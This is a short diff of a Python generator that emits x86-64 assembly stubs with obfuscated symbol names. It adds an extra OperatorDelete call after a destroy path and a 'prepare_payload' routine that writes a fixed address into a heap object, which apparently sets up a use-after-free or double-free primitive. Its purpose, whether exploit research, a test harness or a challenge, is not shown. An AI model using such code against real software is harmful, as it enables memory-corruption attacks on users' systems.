@@ -96,6 +96,7 @@ def native_imports(data, intent, video, user, pad):
                         (b"PadReleaseXXXXX", b"a-z7wxuYO2E#D#E"),
                         (b"PadDestroyXXXXX", b"gjLRZgfb3i0#D#E"),
                         (b"FreeServiceXXXX", b"tIhsqj0qsFE#D#E"),
+                        (b"OperatorDeleteX", b"z+P+xCnWLBk#D#E"),
                         (b"WorkerJoinXXXXX", b"YvmY5Jf0VYU#D#E"),
                         (b"WorkerSelfXXXXX", b"np6xXcXEnXE#D#E"),
                         (b"ReallocServiceX", b"Y7aJ1uydPMo#D#E"),
@@ -1657,6 +1658,7 @@ def make_native(root, llvm, libc=False, constructors=False, intent=False, video=
             call select_thread_output
             mov %fs:0, %rax
             mov %rax, 24(%rsi)
+            call prepare_payload
             .org 0x2940, 0x90
             call PadReleaseXXXXX@PLT
             movb $1, 17(%rsi)
@@ -1670,6 +1672,8 @@ def make_native(root, llvm, libc=False, constructors=False, intent=False, video=
         selected_thread_output:
             ret
         after_destroy:
+            cmpb $0, 0x62002f78
+            jne join_first
             cmpb $1, 0x62002ef8
             je recycle_allocation
             movabs $0xa5a5a5a5a5a5a5a5, %rax
@@ -1754,8 +1758,26 @@ def make_native(root, llvm, libc=False, constructors=False, intent=False, video=
             mov $255, %esi
             mov $8, %edx
             call FillServiceXXXX@PLT
+            cmpb $1, 0x62002f78
+            jne worker_return
+            sub $64, %rsp
+            lea 32(%rsp), %rbp
+            mov -24(%rbp), %rdi
+            .org 0x2b80, 0x90
+            call OperatorDeleteX@PLT
+            add $64, %rsp
+        worker_return:
             add $8, %rsp
             xor %eax, %eax
+            ret
+        prepare_payload:
+            cmpb $0, 0x62002f78
+            je no_payload
+            mov 0x62002e70, %rax
+            movl $0, (%rax)
+            movq $0x804920, 8(%rax)
+            mov %rax, -48(%rsp)
+        no_payload:
             ret
         .endif
         .data
